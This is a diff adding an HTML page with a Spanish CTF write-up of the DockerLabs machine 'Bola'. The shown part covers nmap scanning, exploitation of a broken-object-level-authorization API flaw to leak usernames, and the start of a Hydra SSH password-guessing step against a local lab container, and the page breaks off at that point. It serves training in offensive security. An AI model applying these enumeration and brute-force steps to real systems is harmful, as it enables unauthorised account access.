@@ -1,0 +1,858 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Bola — Writeup DockerLabs | Julio Valcárcel</title>
+<style>
+:root{
+  --bg:#0b0e14; --bg2:#11151f; --card:#141926; --line:#222a3a;
+  --txt:#c7d0e0; --mut:#7b879c; --acc:#00ff9c; --acc2:#268bd2;
+  --red:#ff5f7e; --yel:#ffb000; --pur:#b48cff;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:radial-gradient(1200px 600px at 70% -10%,#16233b 0,var(--bg) 55%) no-repeat,var(--bg);
+  color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+  line-height:1.65;font-size:16.5px}
+.wrap{max-width:880px;margin:0 auto;padding:0 22px 80px}
+code,.mono{font-family:"JetBrains Mono",ui-monospace,SFMono-Regular,Menlo,Consolas,monospace}
+a{color:var(--acc2);text-decoration:none}
+a:hover{text-decoration:underline}
+
+/* HERO */
+.hero{padding:70px 0 34px;border-bottom:1px solid var(--line);margin-bottom:38px}
+.eyebrow{font-family:"JetBrains Mono",monospace;color:var(--acc);letter-spacing:.22em;font-size:12.5px;text-transform:uppercase;margin:0 0 14px}
+h1{font-size:clamp(40px,8vw,70px);line-height:1;margin:0;letter-spacing:-.02em;
+  background:linear-gradient(180deg,#fff,#8fa3c4);-webkit-background-clip:text;background-clip:text;color:transparent}
+.sub{color:var(--mut);margin:16px 0 24px;max-width:640px}
+.badges{display:flex;flex-wrap:wrap;gap:10px}
+.badge{font-family:"JetBrains Mono",monospace;font-size:12.5px;padding:6px 12px;border:1px solid var(--line);
+  border-radius:999px;background:var(--card);color:var(--txt)}
+.badge b{color:var(--acc)}
+.badge.med b{color:var(--yel)}
+
+/* CHAIN */
+.chain{display:flex;flex-wrap:wrap;align-items:center;gap:8px;margin:30px 0 10px;
+  font-family:"JetBrains Mono",monospace;font-size:13.5px}
+.chain .n{padding:7px 12px;border:1px solid var(--line);border-radius:8px;background:var(--card)}
+.chain .n.r{border-color:var(--red);color:#fff;background:linear-gradient(180deg,#2a1420,#141926)}
+.chain .ar{color:var(--acc)}
+
+h2{font-size:27px;margin:54px 0 6px;letter-spacing:-.01em;scroll-margin-top:20px}
+h2 .hash{color:var(--acc);font-family:"JetBrains Mono",monospace;font-size:19px;margin-right:10px}
+h3{font-size:18.5px;margin:30px 0 6px;color:#e6ecf7}
+p{margin:12px 0}
+.lead{color:var(--mut)}
+hr{border:0;border-top:1px solid var(--line);margin:46px 0}
+
+/* inline code */
+p code,li code{background:#1b2130;border:1px solid var(--line);padding:.08em .42em;border-radius:6px;
+  font-size:.88em;color:#ffd9a0}
+
+/* screenshot frame */
+.shot{margin:22px 0 10px;border:1px solid var(--line);border-radius:12px;overflow:hidden;
+  box-shadow:0 18px 50px -20px #000;background:#0d1017}
+.cap{font-size:13px;color:var(--mut);margin:-2px 0 26px;font-style:italic}
+
+/* callouts */
+.note{border:1px solid var(--line);border-left:3px solid var(--acc2);background:#101723;
+  padding:14px 18px;border-radius:10px;margin:20px 0;font-size:15px}
+.note.warn{border-left-color:var(--yel)}
+.note b{color:#fff}
+
+/* table */
+table{width:100%;border-collapse:collapse;margin:22px 0;font-size:14.5px}
+th,td{text-align:left;padding:11px 12px;border-bottom:1px solid var(--line)}
+th{color:var(--acc);font-family:"JetBrains Mono",monospace;font-size:12.5px;text-transform:uppercase;letter-spacing:.08em}
+tr:hover td{background:#10151f}
+
+ul{padding-left:20px}
+li{margin:7px 0}
+
+.foot{margin-top:60px;padding-top:24px;border-top:1px solid var(--line);color:var(--mut);font-size:14px;
+  display:flex;justify-content:space-between;flex-wrap:wrap;gap:10px}
+.kv{color:var(--acc)}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <header class="hero">
+    <p class="eyebrow">DockerLabs · Writeup</p>
+    <h1>Bola</h1>
+    <p class="sub">De una API vulnerable a <b style="color:#fff">root</b>. Un recorrido por la vulnerabilidad número uno del OWASP API Top 10 — <span class="mono" style="color:var(--acc)">Broken Object Level Authorization</span> — encadenada hasta el compromiso total de la máquina.</p>
+    <div class="badges">
+      <span class="badge med">Dificultad&nbsp;<b>Medio</b></span>
+      <span class="badge">Plataforma&nbsp;<b>DockerLabs</b></span>
+      <span class="badge">Categoría&nbsp;<b>API · Web · Linux</b></span>
+      <span class="badge">Autor&nbsp;<b>Julio Valcárcel</b></span>
+    </div>
+    <div class="chain">
+      <span class="n">BOLA (API)</span><span class="ar">→</span>
+      <span class="n">SSH · steven</span><span class="ar">→</span>
+      <span class="n">MySQL</span><span class="ar">→</span>
+      <span class="n">baluadmin</span><span class="ar">→</span>
+      <span class="n">sudo unzip</span><span class="ar">→</span>
+      <span class="n r">root</span>
+    </div>
+  </header>
+
+  <p class="lead">La máquina se llama <em>Bola</em> por un motivo: todo gira en torno a <b>BOLA — Broken Object Level Authorization</b>, el primer riesgo del <a href="https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/" target="_blank" rel="noopener">OWASP API Security Top 10</a>. A partir de esa grieta en una API se encadena acceso por SSH, el saqueo de una base de datos MySQL, un movimiento lateral y una escalada de privilegios abusando de <code>sudo</code>.</p>
+
+  <h2><span class="hash">01</span>Reconocimiento</h2>
+  <p>Arranco con un escaneo completo de puertos TCP y, sobre los que encuentro, scripts por defecto y detección de versiones.</p>
+  <div class="shot"><svg style="width:100%;height:auto;display:block" class="rich-terminal" viewBox="0 0 1165 440.4" xmlns="http://www.w3.org/2000/svg">
+    <!-- Generated with Rich https://www.textualize.io -->
+    <style>
+
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Regular"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Regular.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Regular.woff") format("woff");
+        font-style: normal;
+        font-weight: 400;
+    }
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Bold"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Bold.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Bold.woff") format("woff");
+        font-style: bold;
+        font-weight: 700;
+    }
+
+    .terminal-2898952569-matrix {
+        font-family: Fira Code, monospace;
+        font-size: 20px;
+        line-height: 24.4px;
+        font-variant-east-asian: full-width;
+    }
+
+    .terminal-2898952569-title {
+        font-size: 18px;
+        font-weight: bold;
+        font-family: arial;
+    }
+
+    .terminal-2898952569-r1 { fill: #cc555a }
+.terminal-2898952569-r2 { fill: #268bd2;font-weight: bold }
+.terminal-2898952569-r3 { fill: #2aa198 }
+.terminal-2898952569-r4 { fill: #c5c8c6 }
+.terminal-2898952569-r5 { fill: #eee8d5;font-weight: bold }
+.terminal-2898952569-r6 { fill: #93a1a1 }
+.terminal-2898952569-r7 { fill: #00ff87;font-weight: bold }
+.terminal-2898952569-r8 { fill: #ffb000;font-weight: bold }
+    </style>
+
+    <defs>
+    <clipPath id="terminal-2898952569-clip-terminal">
+      <rect x="0" y="0" width="1145.8" height="389.4" />
+    </clipPath>
+    <clipPath id="terminal-2898952569-line-0">
+    <rect x="0" y="1.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-1">
+    <rect x="0" y="25.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-2">
+    <rect x="0" y="50.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-3">
+    <rect x="0" y="74.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-4">
+    <rect x="0" y="99.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-5">
+    <rect x="0" y="123.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-6">
+    <rect x="0" y="147.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-7">
+    <rect x="0" y="172.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-8">
+    <rect x="0" y="196.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-9">
+    <rect x="0" y="221.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-10">
+    <rect x="0" y="245.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-11">
+    <rect x="0" y="269.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-12">
+    <rect x="0" y="294.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-13">
+    <rect x="0" y="318.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2898952569-line-14">
+    <rect x="0" y="343.1" width="1146.8" height="24.65"/>
+            </clipPath>
+    </defs>
+
+    <rect fill="#292929" stroke="rgba(255,255,255,0.35)" stroke-width="1" x="1" y="1" width="1163" height="438.4" rx="8"/><text class="terminal-2898952569-title" fill="#c5c8c6" text-anchor="middle" x="581" y="27">kali@kali:&#160;~&#160;—&#160;Reconocimiento</text>
+            <g transform="translate(26,22)">
+            <circle cx="0" cy="0" r="7" fill="#ff5f57"/>
+            <circle cx="22" cy="0" r="7" fill="#febc2e"/>
+            <circle cx="44" cy="0" r="7" fill="#28c840"/>
+            </g>
+        
+    <g transform="translate(9, 41)" clip-path="url(#terminal-2898952569-clip-terminal)">
+    
+    <g class="terminal-2898952569-matrix">
+    <text class="terminal-2898952569-r1" x="0" y="20" textLength="48.8" clip-path="url(#terminal-2898952569-line-0)">┌──(</text><text class="terminal-2898952569-r2" x="48.8" y="20" textLength="109.8" clip-path="url(#terminal-2898952569-line-0)">kali㉿kali</text><text class="terminal-2898952569-r1" x="170.8" y="20" textLength="36.6" clip-path="url(#terminal-2898952569-line-0)">)-[</text><text class="terminal-2898952569-r3" x="207.4" y="20" textLength="12.2" clip-path="url(#terminal-2898952569-line-0)">~</text><text class="terminal-2898952569-r1" x="219.6" y="20" textLength="12.2" clip-path="url(#terminal-2898952569-line-0)">]</text><text class="terminal-2898952569-r4" x="1146.8" y="20" textLength="12.2" clip-path="url(#terminal-2898952569-line-0)">
+</text><text class="terminal-2898952569-r1" x="0" y="44.4" textLength="24.4" clip-path="url(#terminal-2898952569-line-1)">└─</text><text class="terminal-2898952569-r2" x="24.4" y="44.4" textLength="12.2" clip-path="url(#terminal-2898952569-line-1)">$</text><text class="terminal-2898952569-r5" x="48.8" y="44.4" textLength="793" clip-path="url(#terminal-2898952569-line-1)">nmap&#160;-p-&#160;--open&#160;--min-rate&#160;5000&#160;-n&#160;-Pn&#160;172.17.0.2&#160;-oN&#160;puertos.txt</text><text class="terminal-2898952569-r4" x="1146.8" y="44.4" textLength="12.2" clip-path="url(#terminal-2898952569-line-1)">
+</text><text class="terminal-2898952569-r6" x="0" y="68.8" textLength="475.8" clip-path="url(#terminal-2898952569-line-2)">Starting&#160;Nmap&#160;7.99&#160;(&#160;https://nmap.org&#160;)</text><text class="terminal-2898952569-r4" x="1146.8" y="68.8" textLength="12.2" clip-path="url(#terminal-2898952569-line-2)">
+</text><text class="terminal-2898952569-r6" x="0" y="93.2" textLength="378.2" clip-path="url(#terminal-2898952569-line-3)">Nmap&#160;scan&#160;report&#160;for&#160;172.17.0.2</text><text class="terminal-2898952569-r4" x="1146.8" y="93.2" textLength="12.2" clip-path="url(#terminal-2898952569-line-3)">
+</text><text class="terminal-2898952569-r6" x="0" y="117.6" textLength="378.2" clip-path="url(#terminal-2898952569-line-4)">Host&#160;is&#160;up&#160;(0.000030s&#160;latency).</text><text class="terminal-2898952569-r4" x="1146.8" y="117.6" textLength="12.2" clip-path="url(#terminal-2898952569-line-4)">
+</text><text class="terminal-2898952569-r4" x="1146.8" y="142" textLength="12.2" clip-path="url(#terminal-2898952569-line-5)">
+</text><text class="terminal-2898952569-r6" x="0" y="166.4" textLength="280.6" clip-path="url(#terminal-2898952569-line-6)">PORT&#160;&#160;&#160;&#160;&#160;&#160;STATE&#160;SERVICE</text><text class="terminal-2898952569-r4" x="1146.8" y="166.4" textLength="12.2" clip-path="url(#terminal-2898952569-line-6)">
+</text><text class="terminal-2898952569-r7" x="0" y="190.8" textLength="231.8" clip-path="url(#terminal-2898952569-line-7)">22/tcp&#160;&#160;&#160;&#160;open&#160;&#160;ssh</text><text class="terminal-2898952569-r4" x="1146.8" y="190.8" textLength="12.2" clip-path="url(#terminal-2898952569-line-7)">
+</text><text class="terminal-2898952569-r7" x="0" y="215.2" textLength="268.4" clip-path="url(#terminal-2898952569-line-8)">12345/tcp&#160;open&#160;&#160;netbus</text><text class="terminal-2898952569-r4" x="1146.8" y="215.2" textLength="12.2" clip-path="url(#terminal-2898952569-line-8)">
+</text><text class="terminal-2898952569-r4" x="1146.8" y="239.6" textLength="12.2" clip-path="url(#terminal-2898952569-line-9)">
+</text><text class="terminal-2898952569-r1" x="0" y="264" textLength="48.8" clip-path="url(#terminal-2898952569-line-10)">┌──(</text><text class="terminal-2898952569-r2" x="48.8" y="264" textLength="109.8" clip-path="url(#terminal-2898952569-line-10)">kali㉿kali</text><text class="terminal-2898952569-r1" x="170.8" y="264" textLength="36.6" clip-path="url(#terminal-2898952569-line-10)">)-[</text><text class="terminal-2898952569-r3" x="207.4" y="264" textLength="12.2" clip-path="url(#terminal-2898952569-line-10)">~</text><text class="terminal-2898952569-r1" x="219.6" y="264" textLength="12.2" clip-path="url(#terminal-2898952569-line-10)">]</text><text class="terminal-2898952569-r4" x="1146.8" y="264" textLength="12.2" clip-path="url(#terminal-2898952569-line-10)">
+</text><text class="terminal-2898952569-r1" x="0" y="288.4" textLength="24.4" clip-path="url(#terminal-2898952569-line-11)">└─</text><text class="terminal-2898952569-r2" x="24.4" y="288.4" textLength="12.2" clip-path="url(#terminal-2898952569-line-11)">$</text><text class="terminal-2898952569-r5" x="48.8" y="288.4" textLength="500.2" clip-path="url(#terminal-2898952569-line-11)">nmap&#160;-sC&#160;-sV&#160;-p22,12345&#160;-n&#160;-Pn&#160;172.17.0.2</text><text class="terminal-2898952569-r4" x="1146.8" y="288.4" textLength="12.2" clip-path="url(#terminal-2898952569-line-11)">
+</text><text class="terminal-2898952569-r6" x="0" y="312.8" textLength="841.8" clip-path="url(#terminal-2898952569-line-12)">22/tcp&#160;&#160;&#160;&#160;open&#160;&#160;ssh&#160;&#160;&#160;&#160;&#160;OpenSSH&#160;9.2p1&#160;Debian&#160;2+deb12u6&#160;(protocol&#160;2.0)</text><text class="terminal-2898952569-r4" x="1146.8" y="312.8" textLength="12.2" clip-path="url(#terminal-2898952569-line-12)">
+</text><text class="terminal-2898952569-r8" x="0" y="337.2" textLength="732" clip-path="url(#terminal-2898952569-line-13)">12345/tcp&#160;open&#160;&#160;http&#160;&#160;&#160;&#160;Werkzeug&#160;httpd&#160;2.2.2&#160;(Python&#160;3.11.2)</text><text class="terminal-2898952569-r4" x="1146.8" y="337.2" textLength="12.2" clip-path="url(#terminal-2898952569-line-13)">
+</text><text class="terminal-2898952569-r6" x="0" y="361.6" textLength="719.8" clip-path="url(#terminal-2898952569-line-14)">|_http-title:&#160;Site&#160;doesn&#x27;t&#160;have&#160;a&#160;title&#160;(application/json).</text><text class="terminal-2898952569-r4" x="1146.8" y="361.6" textLength="12.2" clip-path="url(#terminal-2898952569-line-14)">
+</text><text class="terminal-2898952569-r6" x="0" y="386" textLength="610" clip-path="url(#terminal-2898952569-line-15)">|_http-server-header:&#160;Werkzeug/2.2.2&#160;Python/3.11.2</text><text class="terminal-2898952569-r4" x="1146.8" y="386" textLength="12.2" clip-path="url(#terminal-2898952569-line-15)">
+</text>
+    </g>
+    </g>
+</svg></div>
+  <p class="cap">Dos puertos: SSH (22) y un <b>Werkzeug</b> en el 12345 — una aplicación <b>Flask</b> que responde en <code>application/json</code>. Es una API.</p>
+
+  <h2><span class="hash">02</span>Enumeración de la API — BOLA</h2>
+  <p>Cualquier ruta devuelve un 404 con <code>{"message": "User not found"}</code>: es el manejador de error por defecto, y el nombre de la máquina apunta a un endpoint que recibe un identificador de usuario. El patrón REST habitual lo confirma:</p>
+  <div class="shot"><svg style="width:100%;height:auto;display:block" class="rich-terminal" viewBox="0 0 1165 464.79999999999995" xmlns="http://www.w3.org/2000/svg">
+    <!-- Generated with Rich https://www.textualize.io -->
+    <style>
+
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Regular"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Regular.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Regular.woff") format("woff");
+        font-style: normal;
+        font-weight: 400;
+    }
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Bold"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Bold.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Bold.woff") format("woff");
+        font-style: bold;
+        font-weight: 700;
+    }
+
+    .terminal-3439057446-matrix {
+        font-family: Fira Code, monospace;
+        font-size: 20px;
+        line-height: 24.4px;
+        font-variant-east-asian: full-width;
+    }
+
+    .terminal-3439057446-title {
+        font-size: 18px;
+        font-weight: bold;
+        font-family: arial;
+    }
+
+    .terminal-3439057446-r1 { fill: #cc555a }
+.terminal-3439057446-r2 { fill: #268bd2;font-weight: bold }
+.terminal-3439057446-r3 { fill: #2aa198 }
+.terminal-3439057446-r4 { fill: #c5c8c6 }
+.terminal-3439057446-r5 { fill: #eee8d5;font-weight: bold }
+.terminal-3439057446-r6 { fill: #93a1a1 }
+.terminal-3439057446-r7 { fill: #00ff87;font-weight: bold }
+.terminal-3439057446-r8 { fill: #586e75 }
+    </style>
+
+    <defs>
+    <clipPath id="terminal-3439057446-clip-terminal">
+      <rect x="0" y="0" width="1145.8" height="413.79999999999995" />
+    </clipPath>
+    <clipPath id="terminal-3439057446-line-0">
+    <rect x="0" y="1.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-1">
+    <rect x="0" y="25.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-2">
+    <rect x="0" y="50.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-3">
+    <rect x="0" y="74.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-4">
+    <rect x="0" y="99.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-5">
+    <rect x="0" y="123.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-6">
+    <rect x="0" y="147.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-7">
+    <rect x="0" y="172.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-8">
+    <rect x="0" y="196.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-9">
+    <rect x="0" y="221.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-10">
+    <rect x="0" y="245.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-11">
+    <rect x="0" y="269.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-12">
+    <rect x="0" y="294.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-13">
+    <rect x="0" y="318.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-14">
+    <rect x="0" y="343.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3439057446-line-15">
+    <rect x="0" y="367.5" width="1146.8" height="24.65"/>
+            </clipPath>
+    </defs>
+
+    <rect fill="#292929" stroke="rgba(255,255,255,0.35)" stroke-width="1" x="1" y="1" width="1163" height="462.8" rx="8"/><text class="terminal-3439057446-title" fill="#c5c8c6" text-anchor="middle" x="581" y="27">kali@kali:&#160;~&#160;—&#160;Enumeración&#160;API&#160;(BOLA)</text>
+            <g transform="translate(26,22)">
+            <circle cx="0" cy="0" r="7" fill="#ff5f57"/>
+            <circle cx="22" cy="0" r="7" fill="#febc2e"/>
+            <circle cx="44" cy="0" r="7" fill="#28c840"/>
+            </g>
+        
+    <g transform="translate(9, 41)" clip-path="url(#terminal-3439057446-clip-terminal)">
+    
+    <g class="terminal-3439057446-matrix">
+    <text class="terminal-3439057446-r1" x="0" y="20" textLength="48.8" clip-path="url(#terminal-3439057446-line-0)">┌──(</text><text class="terminal-3439057446-r2" x="48.8" y="20" textLength="109.8" clip-path="url(#terminal-3439057446-line-0)">kali㉿kali</text><text class="terminal-3439057446-r1" x="170.8" y="20" textLength="36.6" clip-path="url(#terminal-3439057446-line-0)">)-[</text><text class="terminal-3439057446-r3" x="207.4" y="20" textLength="12.2" clip-path="url(#terminal-3439057446-line-0)">~</text><text class="terminal-3439057446-r1" x="219.6" y="20" textLength="12.2" clip-path="url(#terminal-3439057446-line-0)">]</text><text class="terminal-3439057446-r4" x="1146.8" y="20" textLength="12.2" clip-path="url(#terminal-3439057446-line-0)">
+</text><text class="terminal-3439057446-r1" x="0" y="44.4" textLength="24.4" clip-path="url(#terminal-3439057446-line-1)">└─</text><text class="terminal-3439057446-r2" x="24.4" y="44.4" textLength="12.2" clip-path="url(#terminal-3439057446-line-1)">$</text><text class="terminal-3439057446-r5" x="48.8" y="44.4" textLength="427" clip-path="url(#terminal-3439057446-line-1)">curl&#160;-s&#160;-i&#160;http://172.17.0.2:12345/</text><text class="terminal-3439057446-r4" x="1146.8" y="44.4" textLength="12.2" clip-path="url(#terminal-3439057446-line-1)">
+</text><text class="terminal-3439057446-r6" x="0" y="68.8" textLength="268.4" clip-path="url(#terminal-3439057446-line-2)">HTTP/1.1&#160;404&#160;NOT&#160;FOUND</text><text class="terminal-3439057446-r4" x="1146.8" y="68.8" textLength="12.2" clip-path="url(#terminal-3439057446-line-2)">
+</text><text class="terminal-3439057446-r6" x="0" y="93.2" textLength="366" clip-path="url(#terminal-3439057446-line-3)">Content-Type:&#160;application/json</text><text class="terminal-3439057446-r4" x="1146.8" y="93.2" textLength="12.2" clip-path="url(#terminal-3439057446-line-3)">
+</text><text class="terminal-3439057446-r6" x="0" y="117.6" textLength="378.2" clip-path="url(#terminal-3439057446-line-4)">{&#160;&quot;message&quot;:&#160;&quot;User&#160;not&#160;found&quot;&#160;}</text><text class="terminal-3439057446-r4" x="1146.8" y="117.6" textLength="12.2" clip-path="url(#terminal-3439057446-line-4)">
+</text><text class="terminal-3439057446-r4" x="1146.8" y="142" textLength="12.2" clip-path="url(#terminal-3439057446-line-5)">
+</text><text class="terminal-3439057446-r1" x="0" y="166.4" textLength="48.8" clip-path="url(#terminal-3439057446-line-6)">┌──(</text><text class="terminal-3439057446-r2" x="48.8" y="166.4" textLength="109.8" clip-path="url(#terminal-3439057446-line-6)">kali㉿kali</text><text class="terminal-3439057446-r1" x="170.8" y="166.4" textLength="36.6" clip-path="url(#terminal-3439057446-line-6)">)-[</text><text class="terminal-3439057446-r3" x="207.4" y="166.4" textLength="12.2" clip-path="url(#terminal-3439057446-line-6)">~</text><text class="terminal-3439057446-r1" x="219.6" y="166.4" textLength="12.2" clip-path="url(#terminal-3439057446-line-6)">]</text><text class="terminal-3439057446-r4" x="1146.8" y="166.4" textLength="12.2" clip-path="url(#terminal-3439057446-line-6)">
+</text><text class="terminal-3439057446-r1" x="0" y="190.8" textLength="24.4" clip-path="url(#terminal-3439057446-line-7)">└─</text><text class="terminal-3439057446-r2" x="24.4" y="190.8" textLength="12.2" clip-path="url(#terminal-3439057446-line-7)">$</text><text class="terminal-3439057446-r5" x="48.8" y="190.8" textLength="463.6" clip-path="url(#terminal-3439057446-line-7)">curl&#160;-s&#160;http://172.17.0.2:12345/user/1</text><text class="terminal-3439057446-r4" x="1146.8" y="190.8" textLength="12.2" clip-path="url(#terminal-3439057446-line-7)">
+</text><text class="terminal-3439057446-r7" x="0" y="215.2" textLength="671" clip-path="url(#terminal-3439057446-line-8)">{&quot;email&quot;:&quot;alice@example.com&quot;,&quot;id&quot;:1,&quot;username&quot;:&quot;alice&quot;}</text><text class="terminal-3439057446-r4" x="1146.8" y="215.2" textLength="12.2" clip-path="url(#terminal-3439057446-line-8)">
+</text><text class="terminal-3439057446-r8" x="0" y="239.6" textLength="866.2" clip-path="url(#terminal-3439057446-line-9)">#&#160;/user/&lt;id&gt;&#160;devuelve&#160;cualquier&#160;objeto&#160;sin&#160;autorización&#160;&#160;→&#160;&#160;BOLA&#160;/&#160;IDOR</text><text class="terminal-3439057446-r4" x="1146.8" y="239.6" textLength="12.2" clip-path="url(#terminal-3439057446-line-9)">
+</text><text class="terminal-3439057446-r4" x="1146.8" y="264" textLength="12.2" clip-path="url(#terminal-3439057446-line-10)">
+</text><text class="terminal-3439057446-r1" x="0" y="288.4" textLength="48.8" clip-path="url(#terminal-3439057446-line-11)">┌──(</text><text class="terminal-3439057446-r2" x="48.8" y="288.4" textLength="109.8" clip-path="url(#terminal-3439057446-line-11)">kali㉿kali</text><text class="terminal-3439057446-r1" x="170.8" y="288.4" textLength="36.6" clip-path="url(#terminal-3439057446-line-11)">)-[</text><text class="terminal-3439057446-r3" x="207.4" y="288.4" textLength="12.2" clip-path="url(#terminal-3439057446-line-11)">~</text><text class="terminal-3439057446-r1" x="219.6" y="288.4" textLength="12.2" clip-path="url(#terminal-3439057446-line-11)">]</text><text class="terminal-3439057446-r4" x="1146.8" y="288.4" textLength="12.2" clip-path="url(#terminal-3439057446-line-11)">
+</text><text class="terminal-3439057446-r1" x="0" y="312.8" textLength="24.4" clip-path="url(#terminal-3439057446-line-12)">└─</text><text class="terminal-3439057446-r2" x="24.4" y="312.8" textLength="12.2" clip-path="url(#terminal-3439057446-line-12)">$</text><text class="terminal-3439057446-r5" x="48.8" y="312.8" textLength="1000.4" clip-path="url(#terminal-3439057446-line-12)">for&#160;i&#160;in&#160;$(seq&#160;1&#160;21);&#160;do&#160;curl&#160;-s&#160;.../user/$i&#160;|&#160;jq&#160;-r&#160;&#x27;.username&#160;//&#160;.message&#x27;;&#160;done</text><text class="terminal-3439057446-r4" x="1146.8" y="312.8" textLength="12.2" clip-path="url(#terminal-3439057446-line-12)">
+</text><text class="terminal-3439057446-r6" x="0" y="337.2" textLength="780.8" clip-path="url(#terminal-3439057446-line-13)">alice&#160;&#160;&#160;bob&#160;&#160;&#160;charlie&#160;&#160;&#160;diana&#160;&#160;&#160;edward&#160;&#160;&#160;fiona&#160;&#160;&#160;george&#160;&#160;&#160;hannah</text><text class="terminal-3439057446-r4" x="1146.8" y="337.2" textLength="12.2" clip-path="url(#terminal-3439057446-line-13)">
+</text><text class="terminal-3439057446-r6" x="0" y="361.6" textLength="732" clip-path="url(#terminal-3439057446-line-14)">ian&#160;&#160;&#160;julia&#160;&#160;&#160;kevin&#160;&#160;&#160;laura&#160;&#160;&#160;michael&#160;&#160;&#160;nina&#160;&#160;&#160;oscar&#160;&#160;&#160;paula</text><text class="terminal-3439057446-r4" x="1146.8" y="361.6" textLength="12.2" clip-path="url(#terminal-3439057446-line-14)">
+</text><text class="terminal-3439057446-r7" x="0" y="386" textLength="366" clip-path="url(#terminal-3439057446-line-15)">quinn&#160;&#160;&#160;rachel&#160;&#160;&#160;steven&#160;&#160;&#160;tina</text><text class="terminal-3439057446-r8" x="402.6" y="386" textLength="280.6" clip-path="url(#terminal-3439057446-line-15)">#&#160;20&#160;usuarios&#160;filtrados</text><text class="terminal-3439057446-r4" x="1146.8" y="386" textLength="12.2" clip-path="url(#terminal-3439057446-line-15)">
+</text><text class="terminal-3439057446-r6" x="0" y="410.4" textLength="207.4" clip-path="url(#terminal-3439057446-line-16)">User&#160;not&#160;found&#160;&#160;&#160;</text><text class="terminal-3439057446-r8" x="207.4" y="410.4" textLength="244" clip-path="url(#terminal-3439057446-line-16)">#&#160;id&#160;21&#160;ya&#160;no&#160;existe</text><text class="terminal-3439057446-r4" x="1146.8" y="410.4" textLength="12.2" clip-path="url(#terminal-3439057446-line-16)">
+</text>
+    </g>
+    </g>
+</svg></div>
+  <p class="cap">El endpoint <code>/user/&lt;id&gt;</code> devuelve los datos de cualquier usuario <b>sin comprobar autorización</b>. Recorriendo los IDs se filtran 20 nombres de usuario válidos.</p>
+  <div class="note warn"><b>Hallazgo extra:</b> el servidor corre Flask con <code>debug=True</code>, lo que deja expuesta la consola interactiva de Werkzeug (<code>/console</code>). No hace falta para esta vía, pero es un fallo de configuración grave y una posible RCE.</div>
+
+  <h2><span class="hash">03</span>Acceso inicial — SSH</h2>
+  <p>Tengo 20 usuarios y un SSH abierto. El fallo más común es la contraseña igual al nombre de usuario. Pruebo cada uno con Hydra (<code>-e s</code> = <em>same as login</em>):</p>
+  <div class="shot"><svg style="width:100%;height:auto;display:block" class="rich-terminal" viewBox="0 0 1165 294.0" xmlns="http://www.w3.org/2000/svg">
+    <!-- Generated with Rich https://www.textualize.io -->
+    <style>
+
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Regular"),
